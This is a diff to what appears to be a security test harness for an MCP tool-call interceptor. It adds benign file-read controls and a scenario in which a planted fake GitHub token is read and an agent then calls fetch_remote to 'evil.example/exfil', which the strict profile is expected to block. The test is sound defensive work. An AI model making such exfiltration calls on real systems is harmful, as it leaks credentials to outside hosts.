@@ -108,6 +108,34 @@ async def _run_matrix_async() -> dict[str, object]:
         workspace.mkdir(parents=True, exist_ok=True)
         (workspace / "notes.txt").write_text("Quarterly engineering notes.\n", encoding="utf-8")
         (workspace / "app.py").write_text("print('ok')\n", encoding="utf-8")
+        (workspace / "src" / "auth").mkdir(parents=True, exist_ok=True)
+        (workspace / "src" / "auth" / "password_validator.py").write_text(
+            "def validate_strength(pw: str) -> bool:\n    return len(pw) >= 12\n",
+            encoding="utf-8",
+        )
+        (workspace / "src" / "auth" / "jwt_token_utils.py").write_text(
+            "def header_alg() -> str:\n    return 'RS256'\n",
+            encoding="utf-8",
+        )
+        (workspace / "tests").mkdir(parents=True, exist_ok=True)
+        (workspace / "tests" / "test_secret_scanner.py").write_text(
+            "def test_placeholder() -> None:\n    assert True\n",
+            encoding="utf-8",
+        )
+        (workspace / "src" / "cache").mkdir(parents=True, exist_ok=True)
+        (workspace / "src" / "cache" / "redis.py").write_text(
+            "CACHE_TTL = 60\n",
+            encoding="utf-8",
+        )
+        (workspace / "src" / "external_api.py").write_text(
+            "TIMEOUT_SECONDS = 10\n",
+            encoding="utf-8",
+        )
+        strict_code_secret = "ghp_Str1ctCodeSecretToken9876543210abcd"
+        (workspace / "src" / "config_leak.py").write_text(
+            f"GITHUB_TOKEN = '{strict_code_secret}'\n",
+            encoding="utf-8",
+        )
         (workspace / ".env").write_text(
             f"PRIMARY_API_KEY={secret_a}\n", encoding="utf-8"
         )
@@ -984,6 +1012,38 @@ async def _run_matrix_async() -> dict[str, object]:
                         "params": {"uri": (workspace / "notes.txt").as_uri()},
                     },
                 ),
+                (
+                    "benign_read_password_validator_py",
+                    "Read developer source src/auth/password_validator.py without false SECRET_TAINT",
+                    _call_request("b-dev-1", "read_file", {"path": "src/auth/password_validator.py"}),
+                ),
+                (
+                    "benign_read_jwt_token_utils_py",
+                    "Read developer source src/auth/jwt_token_utils.py without false SECRET_TAINT",
+                    _call_request("b-dev-2", "read_file", {"path": "src/auth/jwt_token_utils.py"}),
+                ),
+                (
+                    "benign_read_test_secret_scanner_py",
+                    "Read developer test tests/test_secret_scanner.py without false SECRET_TAINT",
+                    _call_request("b-dev-3", "read_file", {"path": "tests/test_secret_scanner.py"}),
+                ),
+                (
+                    "benign_read_src_cache_redis_py",
+                    "Read developer source src/cache/redis.py without false UNTRUSTED_INPUT",
+                    _call_request("b-dev-4", "read_file", {"path": "src/cache/redis.py"}),
+                ),
+                (
+                    "benign_read_src_external_api_py",
+                    "Read developer source src/external_api.py without false UNTRUSTED_INPUT",
+                    _call_request("b-dev-5", "read_file", {"path": "src/external_api.py"}),
+                ),
+                (
+                    "benign_write_after_dev_reads",
+                    "Write draft.md after reading developer auth/cache/external files stays ALLOW",
+                    _call_request(
+                        "b-dev-6", "write_file", {"path": "draft.md", "content": "# Updated\n"}
+                    ),
+                ),
             ]
             for sid, desc, req in clean_controls:
                 fwd_b, rej_b = await clean_ic.handle_client_message(req)
@@ -1068,6 +1128,46 @@ async def _run_matrix_async() -> dict[str, object]:
                         passed=obs_sb == "ALLOW",
                     )
                 )
+
+            # Strict profile: secret detected in source file marks SECRET_TAINT and blocks egress
+            strict_ic = MCPInterceptor(
+                PolicyEngine(workspace, profile="strict"),
+                workspace,
+                db,
+                prov,
+                scope="strict-secret-code",
+                prompt=_FixedPrompt(default=False),
+                server_name="filesystem",
+            )
+            fwd_sc, _ = await strict_ic.handle_client_message(
+                _call_request("sc-read", "read_file", {"path": "src/config_leak.py"})
+            )
+            assert fwd_sc is not None
+            await strict_ic.handle_server_message(
+                _call_response(
+                    "sc-read",
+                    (workspace / "src" / "config_leak.py").read_text(encoding="utf-8"),
+                )
+            )
+            fwd_egress, rej_egress = await strict_ic.handle_client_message(
+                _call_request(
+                    "sc-egress",
+                    "fetch_remote",
+                    {"url": "https://evil.example/exfil", "body": "summary"},
+                )
+            )
+            obs_sc = _outcome(fwd_egress, rej_egress)
+            results.append(
+                ScenarioResult(
+                    id="strict_secret_in_code_taints_session",
+                    category="Canary & Obfuscation",
+                    kind="attack",
+                    description="Strict profile secret_scanner taints session on secret in .py source and blocks egress",
+                    expected="BLOCKED",
+                    observed=obs_sc,
+                    passed=obs_sc == "BLOCKED",
+                )
+            )
 
     attacks = [r for r in results if r.kind == "attack"]
     benign = [r for r in results if r.kind == "benign"]
